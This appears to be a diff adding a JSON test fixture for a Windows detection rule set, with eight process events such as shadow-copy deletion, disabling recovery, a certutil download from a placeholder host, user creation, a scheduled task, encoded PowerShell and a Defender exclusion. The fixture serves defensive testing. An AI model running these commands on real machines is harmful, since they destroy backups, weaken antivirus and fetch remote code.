@@ -1,0 +1,58 @@
+[
+  {
+    "expected_rule": "delete_backups",
+    "Image": "C:\\Windows\\System32\\vssadmin.exe",
+    "OriginalFileName": "VSSADMIN.EXE",
+    "CommandLine": "vssadmin.exe delete shadows /all",
+    "User": "OFFICE\\sam"
+  },
+  {
+    "expected_rule": "disable_recovery",
+    "Image": "C:\\Windows\\System32\\bcdedit.exe",
+    "OriginalFileName": "bcdedit.exe",
+    "CommandLine": "bcdedit.exe /set recoveryenabled no",
+    "User": "OFFICE\\sam"
+  },
+  {
+    "expected_rule": "certutil_download",
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "OriginalFileName": "CertUtil.exe",
+    "CommandLine": "certutil.exe -urlcache -f http://files.example/a.txt a.txt",
+    "User": "OFFICE\\sam"
+  },
+  {
+    "expected_rule": "new_user",
+    "Image": "C:\\Windows\\System32\\net.exe",
+    "OriginalFileName": "net.exe",
+    "CommandLine": "net.exe user helper FakePass1 /add",
+    "User": "OFFICE\\sam"
+  },
+  {
+    "expected_rule": "scheduled_task",
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "OriginalFileName": "schtasks.exe",
+    "CommandLine": "schtasks.exe /create /tn Updater /tr C:\\Temp\\a.exe /sc daily",
+    "User": "OFFICE\\sam"
+  },
+  {
+    "expected_rule": "encoded_powershell",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "CommandLine": "powershell.exe -enc JABhAD0AMQA=",
+    "User": "OFFICE\\sam"
+  },
+  {
+    "expected_rule": "antivirus_exclusion",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "OriginalFileName": "PowerShell.EXE",
+    "CommandLine": "powershell.exe Add-MpPreference -ExclusionPath C:\\Temp",
+    "User": "OFFICE\\sam"
+  },
+  {
+    "expected_rule": "check_privileges",
+    "Image": "C:\\Windows\\System32\\whoami.exe",
+    "OriginalFileName": "whoami.exe",
+    "CommandLine": "whoami.exe /priv",
+    "User": "OFFICE\\sam"
+  }
+]
